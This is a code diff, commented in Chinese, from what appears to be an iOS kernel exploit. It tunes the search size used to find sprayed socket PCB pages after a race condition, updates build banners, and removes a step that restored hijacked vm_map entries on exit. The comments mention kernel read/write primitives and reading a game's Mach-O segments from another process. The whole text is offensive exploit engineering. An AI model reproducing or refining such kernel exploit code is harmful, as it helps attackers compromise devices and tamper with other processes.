@@ -65,12 +65,10 @@ kern_return_t pe_v1(void) {
      * 实测第 1 个 mapping 就能命中 PCB，所以收敛到 1 个 mapping(128MB)。
      */
     /*
-     * BUILD 47：0x2000 -> 0x4000 页（128MB -> 256MB，2 个 mapping）。
-     * 真机日志里频繁出现 "found freed PCB Page"：竞态给到的页里装的是旧 inpcb，
-     * 不在本次喷的 gencnt 范围内。搜索面翻倍能提高命中「我们自己那批 socket」的概率。
-     * 原版是 0x10000 页（1GB / 8 个 mapping），这里取中间值，兼顾内存压力。
+     * BUILD 48：退回 BUILD 44 的取值（0x2000 页 = 128MB / 1 个 mapping）。
+     * BUILD 47 试过 256MB，现象与 44 无法区分，为了「只改一个变量」先还原。
      */
-    uint64_t n_of_total_search_mapping_pages = 0x4000;
+    uint64_t n_of_total_search_mapping_pages = 0x2000;
     // if (g_ctx.is_a18_devices) {
     //     n_of_total_search_mapping_pages = 0x10 * 0x10;
     // }
@@ -794,8 +792,8 @@ int clearsword_run(void) {
     ds_log_open_file();
 
     /* 版本标记：一眼确认装的是哪个包 */
-    LOG_K("################ BUILD 47 ################");
-    LOG_K("# build: 47  search=256MB  strict-proc-match  hijack-restore");
+    LOG_K("################ BUILD 48 ################");
+    LOG_K("# build: 48  = BUILD44 + strict-proc-match  (OOB 路径与 44 逐字节一致)");
     LOG_K("# features: lara vm.m 移植（vmgetptr + vmcreateshmemwithobj）");
     LOG_K("#         + 多页窗口读 vm_map_window / vm_read_remote");
     LOG_K("#         + 阶段 G：游戏 Mach-O 头 + LC_SEGMENT_64 段表");
@@ -1097,10 +1095,6 @@ int clearsword_run(void) {
     }
 
 cleanup:
-    /* BUILD 46：退出前把被改写的 vm_map entry 写回原值，避免内核拆除时 UAF */
-    if (g_ctx.krw_ready) {
-        vm_restore_hijacks();
-    }
     free(g_ctx.shared);
     free(g_ctx.default_file_content);
     free(g_ctx.getsockopt_read_data);
